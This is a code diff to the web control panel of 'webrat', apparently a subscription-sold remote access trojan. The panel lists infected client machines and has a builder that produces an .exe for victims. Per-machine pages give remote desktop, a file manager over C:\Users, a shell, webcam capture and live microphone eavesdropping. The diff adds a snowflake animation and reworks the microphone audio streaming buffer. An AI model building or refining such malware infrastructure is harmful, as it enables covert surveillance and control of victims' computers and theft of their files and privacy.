@@ -17,24 +17,50 @@ td a{color:#e8e8e8;text-decoration:none}
 
 const SNOW = `<script>
 (function(){
-  var cv = null, ctx = null, flakes = [], W = 0, H = 0, raf = 0;
-  function make() {
-    return { x: Math.random()*W, y: Math.random()*H, r: 0.7 + Math.random()*1.9, s: 0.35 + Math.random()*0.9, d: Math.random()*Math.PI*2 };
+  var cv, g, fl, W, H, raf;
+  function mk() {
+    return {
+      x: Math.random() * W, y: Math.random() * H,
+      r: 3 + Math.random() * 7,
+      s: 0.25 + Math.random() * 0.75,
+      a: Math.random() * Math.PI,
+      o: 0.25 + Math.random() * 0.5,
+      w: 0.5 + Math.random() * 0.5
+    };
+  }
+  function flake(f) {
+    g.save();
+    g.translate(f.x, f.y);
+    g.rotate(f.a);
+    g.strokeStyle = 'rgba(255,255,255,' + f.o + ')';
+    g.lineWidth = f.w;
+    g.beginPath();
+    for (var i = 0; i < 6; i++) {
+      var ang = i * Math.PI / 3;
+      var dx = Math.cos(ang), dy = Math.sin(ang);
+      g.moveTo(0, 0);
+      g.lineTo(dx * f.r, dy * f.r);
+      var bx = dx * f.r * 0.62, by = dy * f.r * 0.62;
+      for (var s = -1; s <= 1; s += 2) {
+        var ba = ang + s * 0.72;
+        g.moveTo(bx, by);
+        g.lineTo(bx + Math.cos(ba) * f.r * 0.34, by + Math.sin(ba) * f.r * 0.34);
+      }
+    }
+    g.stroke();
+    g.restore();
   }
   function tick() {
-    ctx.clearRect(0, 0, W, H);
-    ctx.fillStyle = 'rgba(255,255,255,0.75)';
-    for (var i = 0; i < flakes.length; i++) {
-      var f = flakes[i];
-      f.d += 0.01;
+    g.clearRect(0, 0, W, H);
+    for (var i = 0; i < fl.length; i++) {
+      var f = fl[i];
+      f.a += 0.004;
       f.y += f.s;
-      f.x += Math.sin(f.d) * 0.55;
-      if (f.y > H + 6) { f.y = -6; f.x = Math.random()*W; }
-      if (f.x > W + 6) f.x = -6;
-      if (f.x < -6) f.x = W + 6;
-      ctx.beginPath();
-      ctx.arc(f.x, f.y, f.r, 0, 6.2832);
-      ctx.fill();
+      f.x += Math.sin(f.y / 60) * 0.5;
+      if (f.y > H + 12) { f.y = -12; f.x = Math.random() * W; }
+      if (f.x > W + 12) f.x = -12;
+      if (f.x < -12) f.x = W + 12;
+      flake(f);
     }
     raf = requestAnimationFrame(tick);
   }
@@ -43,13 +69,16 @@ const SNOW = `<script>
     cv = document.createElement('canvas');
     cv.id = 'snow';
     document.body.appendChild(cv);
-    ctx = cv.getContext('2d');
+    g = cv.getContext('2d');
     W = cv.width = window.innerWidth;
     H = cv.height = window.innerHeight;
-    flakes = [];
-    var n = Math.min(90, Math.round(W / 16));
-    for (var i = 0; i < n; i++) flakes.push(make());
-    window.addEventListener('resize', function(){ W = cv.width = window.innerWidth; H = cv.height = window.innerHeight; });
+    fl = [];
+    var n = Math.min(70, Math.round(W / 22));
+    for (var i = 0; i < n; i++) fl.push(mk());
+    window.addEventListener('resize', function () {
+      W = cv.width = window.innerWidth;
+      H = cv.height = window.innerHeight;
+    });
     tick();
   }
   if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', start);
@@ -57,17 +86,17 @@ const SNOW = `<script>
 })();
 <\/script>`;
 
-const head = (title, accent) => `<!doctype html><html lang="ru"><head><meta charset="utf-8">
+const head = (title, accent, snow) => `<!doctype html><html lang="ru"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="color-scheme" content="dark"><title>${esc(title)}</title>
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Rubik:wght@400;500;600;700&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="/style.css">
-<style>:root{--acc:${/^#[0-9a-f]{6}$/i.test(accent || '') ? accent : '#9bff4d'}}${extra}</style></head>`;
+<style>:root{--acc:${/^#[0-9a-f]{6}$/i.test(accent || '') ? accent : '#8a8a8a'}}${extra}</style></head>`;
 
 function authPage(mode, error) {
   const reg = mode === 'register';
-  return head(reg ? 'регистрация' : 'вход', '#9bff4d') + `<body><div class="auth">
+  return head(reg ? 'регистрация' : 'вход', '#8a8a8a', true) + `<body><div class="auth">
 <form class="card" method="post" action="/api/${reg ? 'register' : 'login'}">
   <div class="auth-logo">webrat</div>
   <div class="auth-sub">${reg ? 'создание аккаунта' : 'вход в панель'}</div>
@@ -82,7 +111,7 @@ function authPage(mode, error) {
 function sidebar(user, active) {
   const item = (key, label, href) =>
     `<a class="nav-item${active === key ? ' active' : ''}" href="${href}">${label}</a>`;
-  return `<aside><div class="logo">webrat<span>panel v0.5</span></div><nav>
+  return `<aside><div class="logo">webrat<span>panel v0.6</span></div><nav>
 ${item('clients', 'клиенты', '/app')}
 ${item('builder', 'builder', '/app/builder')}
 ${item('settings', 'настройки', '/app/settings')}
@@ -120,33 +149,26 @@ function appPage(user, clients) {
   const rows = clients.map((c) => `<tr class="row">
 <td><a href="/app/client/${encodeURIComponent(c.id)}">${esc(c.host)}</a></td>
 <td>${esc(c.os)}</td><td>${esc(c.ip)}</td><td>${esc(c.tag || '—')}</td>
-<td><span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${c.status === 'on' ? 'online' : 'offline'}</span></td>
-<td><button class="mini" onclick="kill('${esc(c.id)}')">убить</button></td></tr>`).join('');
+<td><span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${c.status === 'on' ? 'online' : 'offline'}</span></td></tr>`).join('');
 
   const body = clients.length
-    ? `<table><thead><tr><th>host</th><th>os</th><th>ip</th><th>тег</th><th>статус</th><th></th></tr></thead><tbody>${rows}</tbody></table>`
+    ? `<table><thead><tr><th>host</th><th>os</th><th>ip</th><th>тег</th><th>статус</th></tr></thead><tbody>${rows}</tbody></table>`
     : `<div class="empty"><div class="empty-i">0</div><h3>клиентов нет</h3>
 <p>Собери exe в разделе builder и запусти на машине — она появится здесь.</p>
 <a class="btn" href="/app/builder">открыть builder</a></div>`;
 
-  return head('клиенты', user.accent) + `<body><div class="app">${sidebar(user, 'clients')}<main>
+  return head('клиенты', user.accent, user.snow !== false) + `<body><div class="app">${sidebar(user, 'clients')}<main>
 <header class="top"><input class="search" placeholder="поиск по host / ip / тегу">
 <span class="pill"><i class="dot ${online ? 'on' : ''}"></i>${online} online</span></header>
 <div class="content">
 <div class="bar"><h2>userlist / ${clients.length}</h2><button class="btn" onclick="location.reload()">обновить</button></div>
-${body}</div></main></div>${user.premium ? '' : paywall()}${SNOW}
-<script>
-async function kill(id) {
-  if (!confirm('отключить клиента?')) return;
-  await fetch('/api/clients/' + encodeURIComponent(id) + '/kill', { method: 'POST' });
-  location.reload();
-}
-</script></body></html>`;
+${body}</div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
+</body></html>`;
 }
 
 function builderPage(user, host) {
   const c2 = host;
-  return head('builder', user.accent) + `<body><div class="app">${sidebar(user, 'builder')}<main>
+  return head('builder', user.accent, user.snow !== false) + `<body><div class="app">${sidebar(user, 'builder')}<main>
 <header class="top"><span class="pill">сборка .exe</span></header>
 <div class="content">
 <div class="bar"><h2>builder</h2><button class="btn pri" id="go">собрать</button></div>
@@ -163,7 +185,7 @@ function builderPage(user, host) {
     <div class="out" id="out">статус: <b>ожидание</b><br>файл: —<br>размер: —</div>
     <a class="btn pri wide" id="dl" style="margin-top:10px;display:none">скачать exe</a>
   </div>
-</div></div></main></div>${user.premium ? '' : paywall()}${SNOW}
+</div></div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
 <script>
 const out = document.getElementById('out');
 const clean = (s) => String(s).replace(/[&<>"]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c]));
@@ -192,8 +214,8 @@ document.getElementById('go').onclick = async () => {
 </script></body></html>`;
 }
 
-function settingsPage(user, accent, error, ok) {
-  return head('настройки', accent) + `<body><div class="app">${sidebar(user, 'settings')}<main>
+function settingsPage(user, accent, snow, error, ok) {
+  return head('настройки', accent, snow) + `<body><div class="app">${sidebar(user, 'settings')}<main>
 <header class="top"><span class="pill">аккаунт</span></header>
 <div class="content">
 <div class="bar"><h2>подписка</h2></div>
@@ -214,6 +236,11 @@ function settingsPage(user, accent, error, ok) {
     <label class="fld"><span>цвет</span><input type="color" name="color" value="${esc(accent)}"></label>
     <button class="btn pri wide">применить</button>
   </form>
+  <h3 style="margin-top:18px">снежинки</h3>
+  <div class="out">сейчас: <b>${snow ? 'включены' : 'выключены'}</b></div>
+  <form method="post" action="/api/snow" style="margin-top:10px">
+    <button class="btn wide">${snow ? 'выключить' : 'включить'}</button>
+  </form>
 </div>
 <div class="bar" style="margin-top:22px"><h2>сессия</h2></div>
 <div class="card" style="max-width:420px">
@@ -223,10 +250,8 @@ function settingsPage(user, accent, error, ok) {
     <button class="btn wide">выйти из аккаунта</button>
   </form>
 </div>
-</div></main></div>${user.premium ? '' : paywall()}${SNOW}</body></html>`;
+</div></main></div>${snow ? SNOW : ''}</body></html>`;
 }
-
-// ---- категории иконок файлов ----
 
 const CAT = [
   [['exe', 'msi', 'bat', 'cmd', 'com', 'scr', 'ps1', 'sh', 'vbs'], '#4da3ff', 'EXE'],
@@ -257,14 +282,14 @@ function clientPage(user, c, tab) {
 <button class="btn pri" id="cplay">старт</button>
 <span class="pill" id="cfps">0 fps</span></div>
 <div class="rd" id="cstage"><img class="shot" id="cscr" alt="" style="display:none;cursor:default">
-<div class="rd-ph" id="cph">веб-камера<br><span>нужен ffmpeg на клиенте</span></div></div>`;
+<div class="rd-ph" id="cph">веб-камера<br><span>ffmpeg скачается автоматически</span></div></div>`;
 
   const mic = `<div class="rd-bar">
 <select id="mdev"><option value="">поиск устройств…</option></select>
 <button class="btn pri" id="mplay">слушать</button>
 <span class="pill" id="mstate">выкл</span></div>
 <div class="meter"><i id="mlevel"></i></div>
-<div class="out" style="margin-top:12px">звук идёт потоком s16le 16 кГц, задержка около секунды</div>`;
+<div class="out" style="margin-top:12px">буфер 0.4 с, s16le 16 кГц</div>`;
 
   const fm = `<div class="fm-path"><button class="btn" id="up">↑</button><input id="path" value="C:\\Users" placeholder="C:\\"><button class="btn" id="go">перейти</button></div>
 <div id="list" class="fm-list">загрузка…</div>
@@ -276,11 +301,11 @@ function clientPage(user, c, tab) {
 
   const body = tab === 'fm' ? fm : tab === 'sh' ? sh : tab === 'cam' ? cam : tab === 'mic' ? mic : rd;
 
-  return head(c.host, user.accent) + `<body><div class="app">${clientSidebar(user, c, tab)}<main>
+  return head(c.host, user.accent, user.snow !== false) + `<body><div class="app">${clientSidebar(user, c, tab)}<main>
 <header class="top">
 <span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${esc(c.host)}</span>
 <span class="pill">${esc(c.user)}</span><span class="pill">${esc(c.ip)}</span><span class="pill">${esc(c.tag || '—')}</span></header>
-<div class="content">${body}</div></main></div>${user.premium ? '' : paywall()}${SNOW}
+<div class="content">${body}</div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
 <script>
 const ID = ${JSON.stringify(c.id)};
 const online = ${c.status === 'on'};
@@ -442,7 +467,7 @@ async function cset(on) {
     cscr.removeAttribute('src');
     cscr.style.display = 'none';
     cph.style.display = '';
-    cph.innerHTML = 'веб-камера<br><span>нужен ffmpeg на клиенте</span>';
+    cph.innerHTML = 'веб-камера<br><span>ffmpeg скачается автоматически</span>';
     cfps.textContent = '0 fps';
     cmd('cam', '', 'stop');
   }
@@ -456,7 +481,9 @@ const mdev = document.getElementById('mdev');
 const mplay = document.getElementById('mplay');
 const mstate = document.getElementById('mstate');
 const mlevel = document.getElementById('mlevel');
-let mlive = false, actx = null, seq = 0, nextT = 0, an = null;
+const RATE = 16000;
+const MAXBUF = RATE * 1.2;
+let mlive = false, actx = null, seq = 0, node = null, q = [], buffered = 0;
 
 async function mfill() {
   const j = await cmd('devices', '');
@@ -475,46 +502,55 @@ async function mfill() {
   }
 }
 
-function push(raw) {
-  const i16 = new Int16Array(raw.buffer, raw.byteOffset, raw.byteLength >> 1);
-  const f32 = new Float32Array(i16.length);
-  for (let i = 0; i < i16.length; i++) f32[i] = i16[i] / 32768;
-  const buf = actx.createBuffer(1, f32.length, 16000);
-  buf.copyToChannel(f32, 0);
-  const src = actx.createBufferSource();
-  src.buffer = buf;
-  src.connect(actx.destination);
-  if (an) src.connect(an);
-  if (nextT < actx.currentTime + 0.05) nextT = actx.currentTime + 0.05;
-  src.start(nextT);
-  nextT += buf.duration;
+function push(f32) {
+  q.push({ d: f32, o: 0 });
+  buffered += f32.length;
+  while (buffered > MAXBUF && q.length > 1) {
+    const c = q.shift();
+    buffered -= c.d.length - c.o;
+  }
+}
+
+function pull(n, out) {
+  let need = n, w = 0;
+  while (need > 0 && q.length) {
+    const c = q[0];
+    const take = Math.min(need, c.d.length - c.o);
+    out.set(c.d.subarray(c.o, c.o + take), w);
+    c.o += take;
+    w += take;
+    need -= take;
+    buffered -= take;
+    if (c.o >= c.d.length) q.shift();
+  }
+  if (need > 0) out.fill(0, w);
+}
+
+function peak(out) {
+  let p = 0;
+  for (let i = 0; i < out.length; i += 4) {
+    const v = Math.abs(out[i]);
+    if (v > p) p = v;
+  }
+  mlevel.style.width = Math.min(100, Math.round(p * 220)) + '%';
 }
 
 async function pump() {
   while (mlive) {
     const r = await fetch(api('/audio?since=' + seq)).then((x) => x.json()).catch(() => null);
-    if (!r) { await new Promise((s) => setTimeout(s, 400)); continue; }
+    if (!mlive) break;
+    if (!r) { await new Promise((s) => setTimeout(s, 300)); continue; }
     seq = r.seq || seq;
     for (const b64 of r.chunks) {
       const s = atob(b64);
       const u = new Uint8Array(s.length);
       for (let i = 0; i < s.length; i++) u[i] = s.charCodeAt(i);
-      push(u);
+      const i16 = new Int16Array(u.buffer, 0, u.byteLength >> 1);
+      const f32 = new Float32Array(i16.length);
+      for (let i = 0; i < i16.length; i++) f32[i] = i16[i] / 32768;
+      push(f32);
     }
   }
-}
-
-function meter() {
-  if (!an) return;
-  const a = new Uint8Array(an.frequencyBinCount);
-  an.getByteTimeDomainData(a);
-  let peak = 0;
-  for (let i = 0; i < a.length; i++) {
-    const v = Math.abs(a[i] - 128) / 128;
-    if (v > peak) peak = v;
-  }
-  mlevel.style.width = Math.min(100, Math.round(peak * 180)) + '%';
-  if (mlive) requestAnimationFrame(meter);
 }
 
 async function mset(on) {
@@ -531,19 +567,25 @@ async function mset(on) {
       mstate.textContent = j.data || 'ошибка';
       return;
     }
-    actx = new (window.AudioContext || window.webkitAudioContext)();
-    an = actx.createAnalyser();
-    an.fftSize = 512;
-    nextT = 0;
+    actx = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: RATE });
+    node = actx.createScriptProcessor(2048, 1, 1);
+    node.onaudioprocess = (e) => {
+      const out = e.outputBuffer.getChannelData(0);
+      pull(out.length, out);
+      peak(out);
+    };
+    node.connect(actx.destination);
+    q = [];
+    buffered = 0;
     seq = 0;
     mstate.textContent = 'в эфире';
-    meter();
     pump();
   } else {
     cmd('mic', '', 'stop');
     mstate.textContent = 'выкл';
     mlevel.style.width = '0';
-    if (actx) { try { actx.close(); } catch {} actx = null; an = null; }
+    if (node) { try { node.disconnect(); } catch {} node = null; }
+    if (actx) { try { actx.close(); } catch {} actx = null; }
   }
 }
 
